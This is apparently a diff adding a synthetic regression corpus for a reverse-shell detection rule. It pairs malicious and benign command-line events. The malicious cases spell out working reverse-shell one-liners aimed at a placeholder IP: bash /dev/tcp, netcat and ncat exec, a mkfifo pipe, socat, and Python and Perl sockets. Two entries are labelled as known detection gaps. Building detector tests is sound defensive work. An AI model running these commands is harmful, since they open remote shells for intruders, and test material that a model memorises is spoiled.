@@ -1,0 +1,322 @@
+{
+ "rule": "SX-021",
+ "description": "Synthetic labeled cases. A regression corpus, not a real-world evaluation.",
+ "cases": [
+  {
+   "id": "SX-021-m01",
+   "rule": "SX-021",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "bash dev tcp",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "bash",
+      "-c",
+      "bash -i >& /dev/tcp/198.51.100.7/4444 0>&1"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-m02",
+   "rule": "SX-021",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "exec file descriptor",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "bash",
+      "-c",
+      "exec 5<>/dev/tcp/198.51.100.7/4444; cat <&5"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-m03",
+   "rule": "SX-021",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "netcat exec",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "nc",
+      "-e",
+      "/bin/sh",
+      "198.51.100.7",
+      "4444"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-m04",
+   "rule": "SX-021",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "ncat exec long flag",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "ncat",
+      "198.51.100.7",
+      "4444",
+      "--exec",
+      "/bin/bash"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-m05",
+   "rule": "SX-021",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "fifo netcat",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 198.51.100.7 4444 >/tmp/f"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-m06",
+   "rule": "SX-021",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "socat",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "socat",
+      "exec:'bash -li',pty",
+      "tcp:198.51.100.7:4444"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-m07",
+   "rule": "SX-021",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "python socket",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "python3",
+      "-c",
+      "import socket,subprocess,os;s=socket.socket();os.dup2(s.fileno(),0);subprocess.call(['/bin/sh'])"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-m08",
+   "rule": "SX-021",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "perl socket",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "perl",
+      "-e",
+      "use Socket;socket(S,PF_INET,SOCK_STREAM,0);exec(\"/bin/sh -i\");"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-g01",
+   "rule": "SX-021",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "script file hides the payload",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "python3",
+      "/tmp/r.py"
+     ],
+     "user": "alice"
+    }
+   ],
+   "known_gap": true
+  },
+  {
+   "id": "SX-021-g02",
+   "rule": "SX-021",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "openssl client without a fifo in the same command",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "openssl",
+      "s_client",
+      "-quiet",
+      "-connect",
+      "198.51.100.7:443"
+     ],
+     "user": "alice"
+    }
+   ],
+   "known_gap": true
+  },
+  {
+   "id": "SX-021-b01",
+   "rule": "SX-021",
+   "label": "benign",
+   "synthetic": true,
+   "note": "port check",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "timeout 1 bash -c '</dev/tcp/10.0.0.5/22' 2>&1"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-b02",
+   "rule": "SX-021",
+   "label": "benign",
+   "synthetic": true,
+   "note": "port check by output",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "echo > /dev/tcp/10.0.0.5/80"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-b03",
+   "rule": "SX-021",
+   "label": "benign",
+   "synthetic": true,
+   "note": "netcat port scan",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "nc",
+      "-zv",
+      "10.0.0.5",
+      "22"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-b04",
+   "rule": "SX-021",
+   "label": "benign",
+   "synthetic": true,
+   "note": "netcat listener",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "nc",
+      "-l",
+      "8080"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-b05",
+   "rule": "SX-021",
+   "label": "benign",
+   "synthetic": true,
+   "note": "socat forwarder",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "socat",
+      "TCP-LISTEN:8080,fork",
+      "TCP:10.0.0.5:80"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-b06",
+   "rule": "SX-021",
+   "label": "benign",
+   "synthetic": true,
+   "note": "python socket client",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "python3",
+      "-c",
+      "import socket; socket.create_connection(('db',5432))"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-021-b07",
+   "rule": "SX-021",
+   "label": "benign",
+   "synthetic": true,
+   "note": "echo of the command",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "echo",
+      "bash -i >& /dev/tcp/198.51.100.7/4444"
+     ],
+     "user": "alice"
+    }
+   ]
+  }
+ ]
+}
